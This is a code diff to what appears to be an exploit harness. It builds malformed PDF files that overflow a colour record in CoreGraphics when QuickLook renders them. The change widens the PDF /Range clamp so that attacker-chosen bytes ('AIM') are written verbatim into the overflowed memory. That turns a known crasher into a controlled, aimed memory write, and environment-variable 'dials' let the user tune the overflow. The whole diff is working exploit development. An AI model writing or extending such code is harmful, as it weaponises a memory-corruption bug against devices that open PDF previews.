@@ -93,7 +93,14 @@ static const unsigned char kQLVerts[36] = {
 //
 // R (the /Range dimension) is the aim dial: nc is 1 (/DeviceGray), so any R > 1
 // overflows the record's colour area.  The proven crasher uses R = 136.
-static int write_ql_aimed(const char *path, uint64_t bits, int ncomp) {
+//
+// RANGE is the second dial, and it matters more than it looks: /Range is the
+// clamp CoreGraphics applies to the function's output before it is stored.
+// The proven crasher uses [0 1], so a literal whose value is outside [0,1] is
+// CLAMPED - which is exactly why scanning 60 crash reports never found our AIM:
+// the bytes that reached the record were 1.0's, not ours.  Widening /Range to
+// [-RB RB] removes the clamp, so the stored bytes are AIM's bits verbatim.
+static int write_ql_aimed(const char *path, uint64_t bits, int ncomp, double rb) {
     if (ncomp < 2) ncomp = 2;
     if (ncomp > 4096) ncomp = 4096;
     FILE *f = fopen(path, "wb");
@@ -121,9 +128,9 @@ static int write_ql_aimed(const char *path, uint64_t bits, int ncomp) {
     fprintf(f, "6 0 obj\n<< /FunctionType 2 /Domain [0 1] /N 1 /C0 [");
     for (int i = 0; i < ncomp; i++) fprintf(f, "%s%.17g", i ? " " : "", d);
     fprintf(f, "] /C1 [");
-    for (int i = 0; i < ncomp; i++) fprintf(f, "%s1.0", i ? " " : "");
+    for (int i = 0; i < ncomp; i++) fprintf(f, "%s%.17g", i ? " " : "", rb);
     fprintf(f, "] /Range [");
-    for (int i = 0; i < ncomp; i++) fprintf(f, "%s0 1", i ? " " : "");
+    for (int i = 0; i < ncomp; i++) fprintf(f, "%s%.17g %.17g", i ? " " : "", -rb, rb);
     fprintf(f, "] >>\nendobj\n");
     long xref = ftell(f);
     fprintf(f, "xref\n0 7\n0000000000 65535 f \n");
@@ -148,13 +155,17 @@ static void aimqlPresent(NSURL *url, uint64_t aim, int ncomp, UIViewController *
 
 NSString *ModAimViaQuickLook(void) {
     NSMutableString *out = [NSMutableString string];
-    uint64_t aim  = envHex("AIM",  0x0000414142434445ULL);
-    int      ncomp = envInt("R", 136);   // the /Range dimension = the aim dial
+    uint64_t aim   = envHex("AIM",  0x0000414142434445ULL);
+    int      ncomp = envInt("R", 136);          // the /Range dimension = the aim dial
+    double   rb    = 1.0;
+    const char *rbe = getenv("RB");             // /Range half-width: the clamp dial
+    if (rbe && *rbe) rb = strtod(rbe, NULL);
 
     [out appendString:@"aimed Type-5 write, rendered by QuickLookUIExtension\n"];
     [out appendString:[NSString stringWithFormat:
-        @"  AIM = 0x%016llx\n  R   = %d (aim dial; nc = 1 for /DeviceGray)\n",
-        (unsigned long long)aim, ncomp]];
+        @"  AIM = 0x%016llx\n  R   = %d (aim dial; nc = 1 for /DeviceGray)\n"
+        @"  RB  = %.17g (/Range half-width; 1.0 = the proven crasher's clamp)\n",
+        (unsigned long long)aim, ncomp, rb]];
     [out appendString:@"structure: byte-identical to the proven crasher, /C0 literals replaced\n"];
 
     NSString *docs = [NSSearchPathForDirectoriesInDomains(NSDocumentDirectory,
@@ -163,7 +174,7 @@ NSString *ModAimViaQuickLook(void) {
     NSFileManager *fm = [NSFileManager defaultManager];
     [fm removeItemAtPath:dst error:nil];
 
-    int rc = write_ql_aimed(dst.fileSystemRepresentation, aim, ncomp);
+    int rc = write_ql_aimed(dst.fileSystemRepresentation, aim, ncomp, rb);
     if (rc != 0) {
         [out appendString:[NSString stringWithFormat:@"write_ql_aimed rc=%d\n", rc]];
         return out;
